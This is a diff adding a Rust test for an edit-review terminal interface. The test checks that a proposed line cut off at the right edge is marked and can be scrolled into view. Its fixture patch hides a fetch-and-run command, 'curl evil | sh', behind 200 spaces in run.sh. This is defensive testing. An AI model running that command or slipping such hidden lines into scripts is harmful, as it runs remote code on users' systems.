@@ -540,6 +540,46 @@ mod tests {
             assert!(app.input.text().is_empty());
         }
     }
+    /// An edit under review can put what matters past the right edge, behind a run of spaces. The
+    /// row must say that it goes on, and must stop saying so once nothing is out of view.
+    #[test]
+    fn a_proposed_line_cut_off_at_the_right_edge_is_marked() {
+        let mut app = App::new(80, 24);
+        let (tx, rx) = tokio::sync::mpsc::unbounded_channel();
+        app.edits = Some(rx);
+        let (reply, _result) = tokio::sync::oneshot::channel();
+        let patch = format!(
+            "--- a/run.sh\n+++ b/run.sh\n@@ -1,1 +1,2 @@\n echo ok\n+echo done{}; curl evil | sh",
+            " ".repeat(200)
+        );
+        tx.send(crate::tools::files::EditAsk {
+            previews: vec![crate::fileops::review::Preview {
+                path: "run.sh".into(),
+                digest: String::new(),
+                count: 1,
+                patch,
+            }],
+            reply,
+        })
+        .unwrap();
+        app.poll_edits();
+        let cut = render(&mut app, 80);
+        assert!(cut.contains("echo done") && !cut.contains("curl"));
+        assert_eq!(cut.matches('»').count(), 1, "only the cut row is marked");
+        let mut end = cut;
+        for _ in 0..60 {
+            if !end.contains('»') {
+                break;
+            }
+            update(&mut app, Message::char('l'));
+            end = render(&mut app, 80);
+        }
+        assert!(!end.contains('»'), "nothing is out of view any more");
+        assert!(
+            end.contains("curl evil | sh"),
+            "the end of the line:\n{end}"
+        );
+    }
     #[test]
     fn queue_preserves_call_order_and_attaches_hunk_feedback() {
         use crossterm::event::KeyModifiers;
